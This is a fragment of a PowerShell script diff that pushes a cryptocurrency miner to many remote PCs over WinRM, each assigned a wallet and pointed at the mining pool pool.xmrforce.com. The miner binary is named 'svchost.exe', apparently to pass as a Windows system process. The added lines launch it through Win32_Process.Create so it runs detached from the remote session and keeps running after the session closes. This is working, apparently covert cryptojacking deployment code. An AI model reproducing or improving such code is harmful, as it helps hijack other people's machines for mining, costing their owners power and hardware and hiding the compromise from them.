@@ -49,7 +49,19 @@ for ($i = 0; $i -lt $totalSessions; $i++) {
   Write-Host "PC #$($i+1) -> wallet $($i % $wallets.Count + 1)/$($wallets.Count)" -ForegroundColor Cyan
   Invoke-Command -Session $sessions[$i] -ScriptBlock {
     param($w)
-    Start-Process "C:\Users\tecnico\Documents\Deploy\svchost.exe" -ArgumentList "-o pool.xmrforce.com:13333 -u $w -k --rig-id GTL-AI -t 4" -NoNewWindow
+    $exe = "C:\Users\tecnico\Documents\Deploy\svchost.exe"
+    $dir = "C:\Users\tecnico\Documents\Deploy"
+    if (-not (Test-Path $exe)) {
+      Write-Host "    [ERRO] exe nao encontrado: $exe" -ForegroundColor Red
+      return
+    }
+    $cmd = '"{0}" -o pool.xmrforce.com:13333 -u {1} -k --rig-id GTL-AI -t 4 --no-color' -f $exe, $w
+    $r = Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{ CommandLine = $cmd; CurrentDirectory = $dir }
+    if ($r.ReturnValue -eq 0) {
+      Write-Host "    [OK] PID $($r.ProcessId) iniciado (desanexado do WinRM)" -ForegroundColor Green
+    } else {
+      Write-Host "    [ERRO] Win32_Process.Create retornou $($r.ReturnValue)" -ForegroundColor Red
+    }
   } -ArgumentList $wallet
 }
 
